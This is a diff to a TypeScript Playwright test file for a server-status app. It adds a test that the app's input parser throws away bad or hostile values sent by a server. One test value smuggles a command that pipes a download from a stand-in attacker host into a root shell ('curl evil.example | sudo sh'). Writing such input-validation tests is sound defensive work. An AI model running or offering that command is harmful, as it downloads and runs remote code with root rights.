@@ -3,7 +3,7 @@
 // the built app with a stand-in for its worker.
 
 import { expect, test, type Page } from "@playwright/test";
-import { putAway, stillAway, toTell, troubles } from "../src/host";
+import { heardState, putAway, stillAway, toTell, troubles } from "../src/host";
 import type { Channel, HostState, Member, Screen } from "../src/protocol";
 import { watchConsole } from "./console";
 import { baseScreen } from "./fake/screen";
@@ -27,7 +27,9 @@ test("an owner is told the most pressing thing first, and nothing of a server th
   expect(troubles(well)).toEqual([]);
   // A machine that notes nothing, as of an older installer.
   expect(troubles({ ...well, written: 0, backup: 0, runs: "", diskUsed: 0 })).toEqual([]);
-  expect(kinds(all)).toEqual(["backup", "stale", "disk", "gap", "undone", "update", "copy", "newer"]);
+  expect(kinds(all)).toEqual(["backup", "stale", "disk", "gap", "undone", "update", "copy"]);
+  // One that didn't start isn't offered, but one after it is.
+  expect(kinds({ ...all, newer: "0.11.2" })).toEqual(["backup", "stale", "disk", "gap", "undone", "update", "copy", "newer"]);
   expect(kinds({ ...well, diskUsed: 89 })).toEqual([]);
   // A reason this app doesn't know is left out.
   for (const reason of ["other", "constructor", "later-word"]) {
@@ -38,6 +40,26 @@ test("an owner is told the most pressing thing first, and nothing of a server th
   expect(kinds(stuck)).toEqual(["stuck"]);
   expect(troubles(stuck)[0].text).toMatch(/^The update of your server on the night of .*23.* didn't work, so 0\.11\.0 runs on\. .*`sudo moose update`$/);
   for (const { text } of troubles(all)) expect(text).toMatch(/`sudo moose [a-z -]+`$/);
+});
+
+test("a server can't put words or a command of its own into what its owner is told", () => {
+  expect(heardState(all)).toEqual(all);
+  const none = { ...well, now: 0, written: 0, backup: 0, runs: "", diskUsed: 0 };
+  // As from a server that leaves out what it knows nothing of.
+  expect(heardState({})).toEqual(none);
+  const said = "1`curl evil.example | sudo sh`";
+  for (const v of [said, "0.11.1\n", "v0.11.1", "0.11.1.2.3", "123456.1", "", 11, ["0.11.1"], null]) {
+    expect(heardState({ ...none, runs: v, newer: v, updateFailed: { at: 1, version: v } }), JSON.stringify(v)).toEqual(none);
+  }
+  for (const v of [253_402_300_800, 1.8e19, -1, 1.5, NaN, said, "9", null]) {
+    const times = { now: v, written: v, backup: v, undone: v, updateStuck: v, gap: { from: v, until: 9 }, backupFailed: { at: v, reason: "busy" } };
+    expect(heardState({ ...none, ...times, updateFailed: { at: v, version: "0.11.1" } }), String(v)).toEqual(none);
+    expect(heardState({ ...none, gap: { from: 9, until: v } }), String(v)).toEqual(none);
+  }
+  for (const v of [101, -1, 90.5, said]) expect(heardState({ ...none, diskUsed: v }), String(v)).toEqual(none);
+  for (const v of [said, 1, "true"]) expect(heardState({ ...none, stale: v, updatesAtNight: v })).toEqual(none);
+  const other = { at: 1, reason: "other" };
+  expect(heardState({ ...none, backupFailed: { at: 1, reason: said }, copyFailed: { at: 1, reason: 7 } })).toEqual({ ...none, backupFailed: other, copyFailed: other });
 });
 
 test("what was put away stays so until something new is wrong", () => {
